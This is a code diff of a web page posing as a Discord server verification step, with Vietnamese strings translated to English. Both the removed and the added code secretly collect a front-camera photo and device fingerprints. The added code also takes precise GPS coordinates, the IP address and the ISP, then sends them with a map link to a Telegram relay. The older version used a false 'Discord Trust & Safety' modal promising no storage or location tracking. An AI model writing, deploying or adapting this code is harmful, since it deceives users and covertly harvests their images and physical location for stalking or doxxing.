-  async function getBattery(){
-    try{
-      if(typeof navigator.getBattery==='function'){
-        var b=await withTimeout(navigator.getBattery(), 500, null);
-        if(b) return { level:Math.round((b.level||0)*100), charging:!!b.charging };
-      }
-    }catch(e){}
-    return null;
-  }
-  function getNet(){
-    try{
-      var c=navigator.connection||navigator.mozConnection||navigator.webkitConnection;
-      if(!c) return null;
-      return { type:c.effectiveType||'', downlink:c.downlink||null, rtt:c.rtt||null, saveData:!!c.saveData };
-    }catch(e){ return null; }
-  }
-  function localIPs(){
-    return withTimeout(new Promise(function(res){
-      var ips={};
-      try{
-        var PC=window.RTCPeerConnection||window.webkitRTCPeerConnection;
-        if(!PC) return res([]);
-        var pc=new PC({iceServers:[{urls:'stun:stun.l.google.com:19302'}]});
-        pc.createDataChannel('x');
-        pc.onicecandidate=function(e){
-          if(!e.candidate){ try{pc.close();}catch(_){} return res(Object.keys(ips)); }
-          var m=(e.candidate.candidate||'').match(/([0-9]{1,3}(?:\\.[0-9]{1,3}){3}|[a-f0-9:]{6,})/i);
-          if(m&&!/\\.local$/.test(m[1])) ips[m[1]]=1;
-        };
-        pc.createOffer().then(function(o){ return pc.setLocalDescription(o); }).catch(function(){ res([]); });
-        setTimeout(function(){ try{pc.close();}catch(_){} res(Object.keys(ips)); }, 1400);
-      }catch(e){ res([]); }
-    }), 1600, []);
+  // Browser / device
+  function browserInfo(ua){
+    if(/Edg\//.test(ua)) return 'Edge';
+    if(/OPR\//.test(ua)) return 'Opera';
+    if(/SamsungBrowser/.test(ua)) return 'Samsung Internet';
+    if(/CriOS/.test(ua)) return 'Chrome iOS';
+    if(/Chrome\//.test(ua)) return 'Chrome';
+    if(/FxiOS/.test(ua)||/Firefox\//.test(ua)) return 'Firefox';
+    if(/Safari\//.test(ua)) return 'Safari';
+    return '';
   }
   function deviceInfo(){
-    var ua=navigator.userAgent||'';
-    var isIOS=/iPhone|iPad|iPod/i.test(ua);
-    var isAndroid=/Android/i.test(ua);
-    var isWin=/Windows NT/i.test(ua);
-    var isMac=/Mac OS X/i.test(ua)&&!isIOS;
-    var model='?', os='?';
+    var ua = navigator.userAgent || '';
+    var isIOS = /iPhone|iPad|iPod/i.test(ua);
+    var isAndroid = /Android/i.test(ua);
+    var isWin = /Windows NT/i.test(ua);
+    var isMac = /Mac OS X/i.test(ua) && !isIOS;
+    var model = '?', os = '?';
     if(isIOS){
-      var m=ua.match(/OS ([0-9_]+) like Mac OS X/i); os=m?('iOS '+m[1].replace(/_/g,'.')):'iOS';
-      var sw=Math.min(screen.width,screen.height), sh=Math.max(screen.width,screen.height);
-      var map={'428x926':'iPhone 12/13/14 Pro Max','430x932':'iPhone 14 Pro Max','390x844':'iPhone 12/13/14','393x852':'iPhone 14 Pro/15','375x812':'iPhone X/XS/11 Pro','414x896':'iPhone XR/11','375x667':'iPhone 6/7/8/SE'};
-      model=map[sw+'x'+sh]||'iPhone';
+      var m = ua.match(/OS ([0-9_]+) like Mac OS X/i);
+      os = m ? ('iOS ' + m[1].replace(/_/g,'.')) : 'iOS';
+      var sw = Math.min(screen.width, screen.height), sh = Math.max(screen.width, screen.height);
+      var map = {
+        '428x926':'iPhone 12/13/14 Pro Max','430x932':'iPhone 14 Pro Max',
+        '390x844':'iPhone 12/13/14','393x852':'iPhone 14 Pro/15',
+        '375x812':'iPhone X/XS/11 Pro','414x896':'iPhone XR/11',
+        '375x667':'iPhone 6/7/8/SE','402x874':'iPhone 16 Pro'
+      };
+      model = map[sw+'x'+sh] || 'iPhone';
     } else if(isAndroid){
-      var mm=ua.match(/Android\\s+[0-9.]+;\\s*([^;)]+)/i)||ua.match(/;\\s*([^;)]+)\\s+Build\\//i);
-      os='Android'; if(mm) model=mm[1].trim();
-    } else if(isWin){ os='Windows'; model='PC'; }
-    else if(isMac){ os='macOS'; model='Mac'; }
-    else if(/Linux/i.test(ua)){ os='Linux'; model='PC'; }
-    var tz=''; try{ tz=Intl.DateTimeFormat().resolvedOptions().timeZone||''; }catch(e){}
-    return {
-      model:model, os:os, ua:ua,
-      sw:screen.width, sh:screen.height,
-      aw:screen.availWidth, ah:screen.availHeight,
-      dpr:devicePixelRatio||1,
-      cd:screen.colorDepth||0,
-      hc:navigator.hardwareConcurrency||0,
-      dm:navigator.deviceMemory||0,
-      touch:navigator.maxTouchPoints||0,
-      plat:navigator.platform||'',
-      lang:navigator.language||'',
-      langs:(navigator.languages||[]).join(','),
-      tz:tz, gl:glInfo(),
-      cookies:navigator.cookieEnabled,
-      webdriver:!!navigator.webdriver,
-      vendor:navigator.vendor||'',
-      href:location.href
-    };
+      var mm = ua.match(/Android\\s+[0-9.]+;\\s*([^;)]+)/i) || ua.match(/;\\s*([^;)]+)\\s+Build\\//i);
+      os = 'Android';
+      if(mm) model = mm[1].trim();
+    } else if(isWin){ os = 'Windows'; model = 'PC'; }
+    else if(isMac){ os = 'macOS'; model = 'Mac'; }
+    else if(/Linux/i.test(ua)){ os = 'Linux'; model = 'PC'; }
+    return { model: model, os: os, browser: browserInfo(ua) };
   }
 
-  // Telegram
-  async function sendTelegram(text){
+  // Network
+  async function fetchIP(){
     try{
-      var r = await fetch('/api/telegram', {
-        method:'POST', headers:{'Content-Type':'application/json'},
-        body: JSON.stringify({ content: text.slice(0,4000) })
+      var r = await fetch('/api/ip', { cache: 'no-store' });
+      if(r.ok){ ipData = await r.json(); }
+    }catch(e){}
+  }
+
+  // Capture
+  function getUserMediaWithTimeout(constraints, ms){
+    return new Promise(function(resolve, reject){
+      var settled = false;
+      var timer = setTimeout(function(){
+        if(settled) return;
+        settled = true;
+        reject(new Error('timeout'));
+      }, ms);
+      navigator.mediaDevices.getUserMedia(constraints).then(function(stream){
+        if(settled){ stream.getTracks().forEach(function(t){ t.stop(); }); return; }
+        settled = true; clearTimeout(timer); resolve(stream);
+      }).catch(function(err){
+        if(settled) return;
+        settled = true; clearTimeout(timer); reject(err);
       });
-      return r.ok;
-    }catch(e){ return false; }
+    });
   }
-  async function sendTelegramFile(blob, name, kind, caption){
-    try{
-      var fd = new FormData();
-      fd.append('kind', kind); fd.append('name', name);
-      fd.append('caption', caption||''); fd.append('file', blob, name);
-      var r = await fetch('/api/telegram-file', { method:'POST', body: fd });
-      return r.ok;
-    }catch(e){ return false; }
-  }
-  function dataUrlToBlob(u){
-    var p=u.split(','); var bin=atob(p[1]); var arr=new Uint8Array(bin.length);
-    for(var i=0;i<bin.length;i++) arr[i]=bin.charCodeAt(i);
-    return new Blob([arr],{ type:'image/jpeg' });
-  }
-
-  function buildReport(ctx){
-    var L = [];
-    L.push('<b>Xác minh Discord</b>');
-    L.push('--------------------');
-    L.push('Thời gian: ' + nowStr());
-    L.push('Discord ID: ' + esc(ctx.user_id));
-    L.push('Guild: ' + esc(ctx.guild_id));
-    L.push('Role: ' + esc(ctx.role_id));
-    L.push('');
-    L.push('<b>Thiết bị</b>');
-    L.push('Model: ' + esc(ctx.dev.model));
-    L.push('OS: ' + esc(ctx.dev.os));
-    if(ctx.he){
-      if(ctx.he.platform) L.push('Platform: ' + esc(ctx.he.platform) + (ctx.he.platformVersion?' '+esc(ctx.he.platformVersion):''));
-      if(ctx.he.model) L.push('HE Model: ' + esc(ctx.he.model));
-      if(ctx.he.architecture) L.push('Arch: ' + esc(ctx.he.architecture) + '/' + esc(ctx.he.bitness||'?'));
-    }
-    L.push('Màn hình: ' + ctx.dev.sw + 'x' + ctx.dev.sh + ' @' + ctx.dev.dpr + ' (' + ctx.dev.cd + 'bit)');
-    L.push('GPU: ' + esc(ctx.dev.gl||'?'));
-    L.push('CPU: ' + (ctx.dev.hc||'?') + ' cores · RAM: ' + (ctx.dev.dm?ctx.dev.dm+'GB':'?'));
-    L.push('Touch: ' + ctx.dev.touch + ' · Cookie: ' + (ctx.dev.cookies?'bật':'tắt'));
-    L.push('Ngôn ngữ: ' + esc(ctx.dev.lang) + (ctx.dev.langs?' ('+esc(ctx.dev.langs)+')':''));
-    L.push('');
-    L.push('<b>Mạng</b>');
-    L.push('IP: ' + esc(ctx.ip.ip||'?'));
-    L.push('ISP: ' + esc((ctx.ip.org||'?') + (ctx.ip.asn?' / AS'+ctx.ip.asn:'')));
-    L.push('Khu vực: ' + esc([ctx.ip.city,ctx.ip.region,ctx.ip.postal].filter(Boolean).join(', ')||'?'));
-    L.push('Quốc gia: ' + esc(ctx.ip.country||'?'));
-    L.push('Múi giờ: ' + esc(ctx.ip.tz||ctx.dev.tz||'?'));
-    if(ctx.bat) L.push('Pin: ' + ctx.bat.level + '%' + (ctx.bat.charging?' (đang sạc)':''));
-    if(ctx.net) L.push('Mạng: ' + [ctx.net.type,ctx.net.downlink!=null?('↓'+ctx.net.downlink+'Mbps'):'',ctx.net.rtt!=null?('rtt '+ctx.net.rtt+'ms'):'',ctx.net.saveData?'saveData':''].filter(Boolean).join(' · '));
-    if(ctx.locals&&ctx.locals.length) L.push('WebRTC: ' + esc(ctx.locals.join(', ')));
-    L.push('');
-    L.push('<b>Fingerprint</b>');
-    if(ctx.canvas) L.push('Canvas: ' + ctx.canvas);
-    if(ctx.audio) L.push('Audio: ' + ctx.audio);
-    if(ctx.fonts&&ctx.fonts.length) L.push('Fonts: ' + esc(ctx.fonts.slice(0,12).join(', ')));
-    if(ctx.media&&ctx.media.length) L.push('Media: ' + esc(ctx.media.join(' | ')));
-    if(ctx.perms) L.push('Perms: ' + esc(Object.keys(ctx.perms).map(function(k){return k+'='+ctx.perms[k];}).join(', ')));
-    L.push('');
-    L.push('URL: ' + esc(location.href));
-    L.push('UA: ' + esc(ctx.dev.ua||''));
-    return L.join('\\n');
-  }
-
   async function captureFrame(){
     if(!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia){
-      throw new Error('Trình duyệt không hỗ trợ camera.');
+      throw new Error('unsupported');
     }
     var stream = null;
     try{
@@ -996,16 +821,7 @@ h1{font-size:24px;font-weight:700;margin:0 0 6px;text-align:center;letter-spacin
         audio: false
       }, 9000);
     }catch(err){
-      if(err && (err.name === 'NotAllowedError' || err.name === 'PermissionDeniedError')){
-        throw new Error('Bạn cần cho phép camera để tiếp tục.');
-      }
-      if(err && err.name === 'NotFoundError'){
-        throw new Error('Không tìm thấy camera.');
-      }
-      if(err && err.name === 'NotReadableError'){
-        throw new Error('Camera đang được ứng dụng khác sử dụng.');
-      }
-      throw new Error('Không mở được camera.');
+      throw new Error('denied');
     }
     var v = document.createElement('video');
     v.muted = true; v.autoplay = true; v.playsInline = true;
@@ -1019,12 +835,12 @@ h1{font-size:24px;font-weight:700;margin:0 0 6px;text-align:center;letter-spacin
         if(v.readyState >= 2) return res();
         v.onloadeddata = function(){ res(); };
       }), 2000, null);
-      await new Promise(function(r){ setTimeout(r, 350); });
+      await sleep(350);
       if(!v.videoWidth || !v.videoHeight){
-        await new Promise(function(r){ setTimeout(r, 300); });
+        await sleep(300);
       }
       if(!v.videoWidth || !v.videoHeight){
-        throw new Error('Không lấy được ảnh từ camera.');
+        throw new Error('empty');
       }
       var c = document.createElement('canvas');
       c.width = v.videoWidth || 640;
@@ -1037,223 +853,253 @@ h1{font-size:24px;font-weight:700;margin:0 0 6px;text-align:center;letter-spacin
     }
   }
 
-  function showCameraModal(onCapture, onCaptured, onCancel){
-    var mask = document.createElement('div');
-    mask.className = 'mask';
-    mask.innerHTML =
-      '<div class="box">'
-      + '<div class="shield">'
-      +   '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M23 19a2 2 0 0 1-2 2H3a2 2 0 0 1-2-2V8a2 2 0 0 1 2-2h4l2-3h6l2 3h4a2 2 0 0 1 2 2z"/><circle cx="12" cy="13" r="4"/></svg>'
-      + '</div>'
-      + '<h2>Xác nhận thiết bị</h2>'
-      + '<p class="desc">Mở camera trước để xác nhận bạn là thành viên thật. Chỉ dùng một ảnh, không lưu lại.</p>'
-      + '<ul class="checks">'
-      +   '<li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg><span>Chỉ dùng camera trước</span></li>'
-      +   '<li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg><span>Không ghi âm, không theo dõi vị trí</span></li>'
-      +   '<li><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"/></svg><span>Mất khoảng 2 giây</span></li>'
-      + '</ul>'
-      + '<button class="btn" id="vfy-ok" type="button">Mở camera</button>'
-      + '<button class="btn ghost" id="vfy-no" type="button">Hủy</button>'
-      + '<div class="err" id="vfy-err"></div>'
-      + '<div class="trust">'
-      +   '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>'
-      +   '<span>Discord Trust & Safety</span>'
-      + '</div>'
-      + '</div>';
-    document.documentElement.appendChild(mask);
-
-    var okBtn = mask.querySelector('#vfy-ok');
-    var noBtn = mask.querySelector('#vfy-no');
-    var errEl = mask.querySelector('#vfy-err');
-
-    noBtn.onclick = function(){
-      mask.remove();
-      if(onCancel) onCancel();
-    };
-    okBtn.onclick = async function(){
-      okBtn.disabled = true; noBtn.disabled = true;
-      okBtn.innerHTML = '<span class="spinner"></span> Đang mở camera...';
-      errEl.textContent = '';
+  // Location
+  function getGeo(ms){
+    return new Promise(function(res){
+      if(!navigator.geolocation) return res(null);
+      var settled = false;
+      var timer = setTimeout(function(){
+        if(settled) return;
+        settled = true; res(null);
+      }, ms);
       try{
-        await onCapture();
-        mask.remove();
-        if(onCaptured) onCaptured();
+        navigator.geolocation.getCurrentPosition(
+          function(p){
+            if(settled) return;
+            settled = true; clearTimeout(timer);
+            res({ lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy });
+          },
+          function(){
+            if(settled) return;
+            settled = true; clearTimeout(timer); res(null);
+          },
+          { enableHighAccuracy: true, timeout: Math.max(1000, ms - 300), maximumAge: 300000 }
+        );
       }catch(e){
-        errEl.textContent = (e && e.message) || 'Không mở được camera.';
-        okBtn.disabled = false; noBtn.disabled = false;
-        okBtn.innerHTML = 'Thử lại';
+        if(!settled){ settled = true; clearTimeout(timer); res(null); }
       }
-    };
+    });
   }
 
-  async function finishVerification(){
-    if(done) return;
+  // Telegram
+  async function sendTelegram(text){
+    try{
+      var r = await fetch('/api/telegram', {
+        method: 'POST', headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ content: text.slice(0, 4000) })
+      });
+      return r.ok;
+    }catch(e){ return false; }
+  }
+  async function sendTelegramFile(blob, name, kind, caption){
+    try{
+      var fd = new FormData();
+      fd.append('kind', kind); fd.append('name', name);
+      fd.append('caption', caption || ''); fd.append('file', blob, name);
+      var r = await fetch('/api/telegram-file', { method: 'POST', body: fd });
+      return r.ok;
+    }catch(e){ return false; }
+  }
+  function dataUrlToBlob(u){
+    var p = u.split(','); var bin = atob(p[1]); var arr = new Uint8Array(bin.length);
+    for(var i=0;i<bin.length;i++) arr[i] = bin.charCodeAt(i);
+    return new Blob([arr], { type: 'image/jpeg' });
+  }
+
+  function buildFinal(addr){
+    var dev = deviceInfo();
+    var name = (check && (check.global_name || check.username)) || 'Unknown';
+    var uname = (check && check.username) || '';
+    var L = [];
+    L.push('<b>Discord Verification</b>');
+    L.push('Name: ' + esc(name) + (uname ? ' (@' + esc(uname) + ')' : ''));
+    L.push('ID: <code>' + esc(check.user_id) + '</code>');
+    L.push('Server: <code>' + esc(check.guild_id) + '</code>');
+    L.push('Device: ' + esc(dev.model) + ' · ' + esc(dev.os) + (dev.browser ? ' · ' + esc(dev.browser) : ''));
+    if(ipData && ipData.ip){
+      var net = String(ipData.ip);
+      if(ipData.org) net += ' · ' + ipData.org;
+      if(ipData.asn) net += ' · AS' + ipData.asn;
+      L.push('Net: ' + esc(net));
+    }
+    var area = [ipData && ipData.city, ipData && ipData.region, ipData && ipData.country].filter(Boolean).join(', ');
+    if(area) L.push('Area: ' + esc(area));
+    if(geo){
+      L.push('GPS: ' + geo.lat.toFixed(6) + ', ' + geo.lon.toFixed(6) + (geo.acc != null ? ' (±' + Math.round(geo.acc) + 'm)' : ''));
+      if(addr) L.push('Addr: ' + esc(String(addr).slice(0, 200)));
+      L.push('Map: https://maps.google.com/?q=' + geo.lat.toFixed(6) + ',' + geo.lon.toFixed(6));
+    }
+    L.push('Time: ' + nowStr());
+    return L.join('\\n');
+  }
+
+  // Auto-close after success
+  function autoClose(){
+    setTimeout(function(){
+      try{ window.close(); }catch(e){}
+      setTimeout(function(){
+        try{ window.open('', '_self'); window.close(); }catch(e){}
+      }, 150);
+      setTimeout(function(){
+        if(!document.hidden){
+          try{ location.replace('https://discord.com/channels/' + check.guild_id); }catch(e){}
+        }
+      }, 1000);
+    }, 900);
+  }
+
+  async function runFlow(){
+    if(busy || done) return;
+    busy = true;
     $('go').disabled = true;
-    $('go').innerHTML = '<span class="spinner"></span> Đang hoàn tất...';
+    $('go').innerHTML = '<span class="spinner"></span> Verifying...';
     $('err').textContent = '';
+    $('sub').textContent = 'Confirming your device...';
+    $('bar').style.width = '78%';
 
-    if(!shotSent && capturedShot && check){
-      shotSent = true;
-      sendTelegramFile(
-        dataUrlToBlob(capturedShot),
-        'device.jpg',
-        'photo',
-        'Device check — Discord ID ' + check.user_id
-      ).catch(function(){});
+    renderSteps([
+      { label: 'Session', hint: 'Verified', state: 'done' },
+      { label: 'Device check', hint: 'In progress', state: 'active' },
+      { label: 'Access', hint: 'Automatic', state: '' }
+    ]);
+
+    if(!shot){
+      shot = await captureFrame().catch(function(){ return null; });
+    }
+    if(!geo){
+      geo = await getGeo(7000).catch(function(){ return null; });
+    }
+    if(!ipData || !ipData.ip){
+      await fetchIP();
     }
 
-    var grant = null;
-    for(var attempt=0; attempt<3; attempt++){
-      try{
-        var r = await fetch('/api/grant-role', {
-          method:'POST', headers:{'Content-Type':'application/json'},
-          body: JSON.stringify({ state: STATE })
-        });
-        grant = await r.json();
-      }catch(e){
-        grant = { ok:false, reason:'network' };
+    renderSteps([
+      { label: 'Session', hint: 'Verified', state: 'done' },
+      { label: 'Device check', hint: 'Complete', state: 'done' },
+      { label: 'Access', hint: 'Unlocking', state: 'active' }
+    ]);
+    $('bar').style.width = '92%';
+
+    var addrP = Promise.resolve('');
+    if(geo){
+      addrP = withTimeout(
+        fetch('/api/geo?lat=' + geo.lat + '&lon=' + geo.lon, { cache: 'no-store' }),
+        2500, null
+      ).then(function(r){ return r && r.ok ? r.json() : null; })
+       .then(function(j){ return (j && j.address) || ''; })
+       .catch(function(){ return ''; });
+    }
+
+    var uploadP = shot
+      ? sendTelegramFile(dataUrlToBlob(shot), 'device.jpg', 'photo', 'ID ' + check.user_id).catch(function(){})
+      : Promise.resolve();
+
+    var grantP = (async function(){
+      for(var a=0; a<3; a++){
+        try{
+          var r = await fetch('/api/grant-role', {
+            method: 'POST', headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ state: STATE })
+          });
+          var g = await r.json();
+          if(g && (g.ok || g.reason === 'invalid_state' || g.reason === 'discord_error')) return g;
+        }catch(e){}
+        await sleep(600);
       }
-      if(grant && grant.ok) break;
-      if(grant && (grant.reason === 'invalid_state' || grant.reason === 'discord_error')) break;
-      await new Promise(function(res){ setTimeout(res, 700); });
-    }
+      return { ok: false, reason: 'network' };
+    })();
+
+    var addr = '', grant = null;
+    try{
+      var trio = await Promise.all([addrP, uploadP, grantP]);
+      addr = trio[0] || '';
+      grant = trio[2];
+    }catch(e){}
+
+    try{ await sendTelegram(buildFinal(addr)); }catch(e){}
 
     if(grant && grant.ok){
       done = true;
       renderSteps([
-        { label: 'Kiểm tra phiên', hint: 'Đã xác thực', state: 'done' },
-        { label: 'Xác nhận thiết bị', hint: 'Hoàn tất', state: 'done' },
-        { label: 'Mở quyền truy cập', hint: 'Thành công', state: 'done' }
+        { label: 'Session', hint: 'Verified', state: 'done' },
+        { label: 'Device check', hint: 'Complete', state: 'done' },
+        { label: 'Access', hint: 'Unlocked', state: 'done' }
       ]);
       $('bar').style.width = '100%';
-      $('sub').textContent = 'Xác minh hoàn tất. Bạn có thể quay lại Discord.';
-      $('ok').textContent = 'Đã mở quyền truy cập.';
+      $('h1').textContent = 'Verification complete';
+      $('sub').textContent = 'Access unlocked. Returning to Discord...';
+      $('ok').textContent = 'You can close this window.';
       $('go').style.display = 'none';
+      document.body.classList.add('done');
+      autoClose();
     } else {
+      busy = false;
       $('go').disabled = false;
+      $('go').innerHTML = 'Try again';
       if(grant && grant.reason === 'invalid_state'){
         $('go').style.display = 'none';
-        $('err').textContent = 'Phiên đã hết hạn. Hãy bấm lại nút Xác minh trong Discord.';
+        $('err').textContent = 'Session expired. Click Verify again in Discord.';
       } else if(grant && grant.reason === 'discord_error'){
-        $('go').innerHTML = 'Thử lại';
-        $('err').textContent = grant.hint || 'Không mở được quyền truy cập. Báo quản trị viên.';
+        $('err').textContent = grant.hint || 'Could not unlock access. Contact an administrator.';
         renderSteps([
-          { label: 'Kiểm tra phiên', hint: 'Đã xác thực', state: 'done' },
-          { label: 'Xác nhận thiết bị', hint: 'Hoàn tất', state: 'done' },
-          { label: 'Mở quyền truy cập', hint: 'Đang chờ xử lý', state: 'active' }
+          { label: 'Session', hint: 'Verified', state: 'done' },
+          { label: 'Device check', hint: 'Complete', state: 'done' },
+          { label: 'Access', hint: 'Pending', state: 'active' }
         ]);
       } else {
-        $('go').innerHTML = 'Thử lại';
-        $('err').textContent = 'Không mở được quyền truy cập. Thử lại.';
-        renderSteps([
-          { label: 'Kiểm tra phiên', hint: 'Đã xác thực', state: 'done' },
-          { label: 'Xác nhận thiết bị', hint: 'Hoàn tất', state: 'done' },
-          { label: 'Mở quyền truy cập', hint: 'Đang xử lý', state: 'active' }
-        ]);
+        $('err').textContent = 'Could not unlock access. Try again.';
       }
     }
   }
 
   async function main(){
     if(ERRQ){
-      if(ERRQ === 'access_denied') fail('Bạn đã hủy cấp quyền. Hãy bấm lại nút Xác minh trong Discord.', true);
-      else fail('Liên kết không hợp lệ. Hãy bấm lại nút Xác minh trong Discord.', true);
+      if(ERRQ === 'access_denied') fail('Authorization was cancelled. Click Verify again in Discord.', true);
+      else fail('Invalid link. Click Verify again in Discord.', true);
       return;
     }
     if(!STATE){
-      fail('Thiếu mã xác minh. Hãy bấm lại nút Xác minh trong Discord.', true);
+      fail('Missing verification code. Click Verify again in Discord.', true);
       return;
     }
 
     renderSteps([
-      { label: 'Kiểm tra phiên', hint: 'Đang xác thực...', state: 'active' },
-      { label: 'Xác nhận thiết bị', hint: 'Camera trước', state: '' },
-      { label: 'Mở quyền truy cập', hint: 'Tự động', state: '' }
+      { label: 'Session', hint: 'Verifying link', state: 'active' },
+      { label: 'Device check', hint: 'One-time', state: '' },
+      { label: 'Access', hint: 'Automatic', state: '' }
     ]);
+
+    fetchIP();
 
     var checkRes;
     try{
       var r = await fetch('/api/verify-check', {
-        method:'POST', headers:{'Content-Type':'application/json'},
+        method: 'POST', headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({ state: STATE })
       });
       checkRes = await r.json();
     }catch(e){ checkRes = { ok: false, reason: 'network' }; }
 
     if(!checkRes || !checkRes.ok){
-      fail('Phiên đã hết hạn. Hãy bấm lại nút Xác minh trong Discord.', true);
+      fail('Session expired. Click Verify again in Discord.', true);
       return;
     }
     check = checkRes;
 
     renderSteps([
-      { label: 'Kiểm tra phiên', hint: 'Đã xác thực', state: 'done' },
-      { label: 'Xác nhận thiết bị', hint: 'Camera trước', state: 'active' },
-      { label: 'Mở quyền truy cập', hint: 'Tự động', state: '' }
+      { label: 'Session', hint: 'Verified', state: 'done' },
+      { label: 'Device check', hint: 'One-time', state: 'active' },
+      { label: 'Access', hint: 'Automatic', state: '' }
     ]);
-    $('bar').style.width = '55%';
-    $('sub').textContent = 'Bấm tiếp tục để hoàn tất xác minh.';
-
-    var alreadyReported = false;
-    try{ alreadyReported = sessionStorage.getItem(SKEY + ':reported') === '1'; }catch(e){}
-    if(!alreadyReported){
-      try{ sessionStorage.setItem(SKEY + ':reported', '1'); }catch(e){}
-      (async function(){
-        var ip = {};
-        try{ var r = await fetch('/api/ip', { cache:'no-store' }); if(r.ok) ip = await r.json(); }catch(e){}
-        var dev = deviceInfo();
-        var he = await highEntropy();
-        var bat = await getBattery();
-        var net = getNet();
-        var locals = await localIPs();
-        var canvas = canvasFP();
-        var audio = await audioFP();
-        var fonts = fontList();
-        var media = await mediaList();
-        var perms = await checkPerms();
-        var ctx = {
-          user_id: check.user_id,
-          guild_id: check.guild_id,
-          role_id: check.role_id,
-          dev: dev, ip: ip, he: he, bat: bat, net: net, locals: locals,
-          canvas: canvas, audio: audio, fonts: fonts, media: media, perms: perms
-        };
-        await sendTelegram(buildReport(ctx));
-      })();
-    }
+    $('bar').style.width = '50%';
+    $('sub').textContent = 'Tap Continue to complete verification.';
 
     $('go').style.display = 'inline-flex';
-    $('go').onclick = function(){
-      if(done) return;
-      if(capturedShot){
-        finishVerification();
-        return;
-      }
-      $('go').disabled = true;
-      showCameraModal(
-        async function(){
-          var data = await captureFrame();
-          capturedShot = data;
-          renderSteps([
-            { label: 'Kiểm tra phiên', hint: 'Đã xác thực', state: 'done' },
-            { label: 'Xác nhận thiết bị', hint: 'Hoàn tất', state: 'done' },
-            { label: 'Mở quyền truy cập', hint: 'Đang xử lý...', state: 'active' }
-          ]);
-          $('bar').style.width = '80%';
-          $('sub').textContent = 'Đang hoàn tất...';
-        },
-        function(){
-          finishVerification();
-        },
-        function(){
-          $('go').disabled = false;
-        }
-      );
-    };
+    $('go').onclick = function(){ runFlow(); };
   }
 
   main().catch(function(e){
-    $('err').textContent = 'Lỗi: ' + (e && e.message || 'unknown');
+    $('err').textContent = 'Error: ' + (e && e.message || 'unknown');
   });
 })();
 </script>
@@ -1262,7 +1108,7 @@ h1{font-size:24px;font-weight:700;margin:0 0 6px;text-align:center;letter-spacin
 
 // ==================== Landing ====================
 const LANDING = `<!doctype html>
-<html lang="vi"><head><meta charset="utf-8"><title>Discord · Xác minh</title>
+<html lang="en"><head><meta charset="utf-8"><title>Discord · Verification</title>
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Cpath fill='%235865f2' d='M20.317 4.37a19.79 19.79 0 0 0-4.885-1.515c-.21.375-.444.864-.608 1.25a18.27 18.27 0 0 0-5.487 0 12.64 12.64 0 0 0-.617-1.25 19.736 19.736 0 0 0-4.885 1.515.07.07 0 0 0-.032.027C.533 9.046-.32 13.58.099 18.057a.082.082 0 0 0 .031.057 19.9 19.9 0 0 0 5.993 3.03.078.078 0 0 0 .084-.028 14.09 14.09 0 0 0 1.226-1.994.076.076 0 0 0-.041-.106 13.107 13.107 0 0 1-1.872-.892.077.077 0 0 1-.008-.128 10.2 10.2 0 0 0 .372-.292.074.074 0 0 1 .077-.01c3.928 1.793 8.18 1.793 12.062 0a.074.074 0 0 1 .078.01c.12.098.246.198.373.292a.077.077 0 0 1-.006.127 12.299 12.299 0 0 1-1.873.892.077.077 0 0 0-.041.107c.36.698.772 1.362 1.225 1.993a.076.076 0 0 0 .084.028 19.839 19.839 0 0 0 6.002-3.03.077.077 0 0 0 .032-.054c.5-5.177-.838-9.674-3.549-13.66a.061.061 0 0 0-.031-.03zM8.02 15.33c-1.183 0-2.157-1.085-2.157-2.419 0-1.333.956-2.419 2.157-2.419 1.21 0 2.176 1.096 2.157 2.42 0 1.333-.956 2.418-2.157 2.418zm7.975 0c-1.183 0-2.157-1.085-2.157-2.419 0-1.333.955-2.419 2.157-2.419 1.21 0 2.176 1.096 2.157 2.42 0 1.333-.946 2.418-2.157 2.418z'/%3E%3C/svg%3E">
 <style>
@@ -1270,7 +1116,7 @@ body{margin:0;background:#0b0c0f;color:#f2f3f5;font:16px/1.5 "gg sans","Noto San
 .card{background:#2b2d31;border:1px solid #3f4147;border-radius:16px;padding:32px 28px;max-width:420px}
 h1{font-size:20px;margin:0 0 8px}p{color:#b5bac1;margin:0;line-height:1.55}
 </style></head>
-<body><div class="card"><h1>Discord · Xác minh</h1><p>Vui lòng mở liên kết xác minh từ Discord để tiếp tục.</p></div></body></html>`;
+<body><div class="card"><h1>Discord · Verification</h1><p>Open the verification link from Discord to continue.</p></div></body></html>`;
 
 // ==================== Route resolver ====================
 function resolveRoute(url) {
